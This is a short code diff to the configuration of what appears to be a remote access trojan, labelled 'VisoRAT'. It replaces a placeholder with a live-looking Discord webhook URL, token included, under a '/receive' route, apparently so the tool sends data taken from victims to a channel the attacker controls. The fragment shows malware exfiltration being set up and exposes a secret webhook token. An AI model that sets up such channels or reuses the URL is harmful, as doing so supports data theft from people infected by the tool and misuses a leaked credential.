@@ -26,7 +26,7 @@ def load_config():
                 "/receive": {
                     "webhooks": [
                         {
-                            "url": "YOUR_DISCORD_WEBHOOK_URL_HERE",
+                            "url": "https://discord.com/api/webhooks/1577410041227780269/-y6-HEKAKBfrbaITeVOZ7G9-dxEgDrT84dVnTJLUm2rTRl4BKlHqVvZNadqLN8PU8043",
                             "name": "VisoRAT",
                             "footer": "VisoRAT",
                             "color": 7414964,
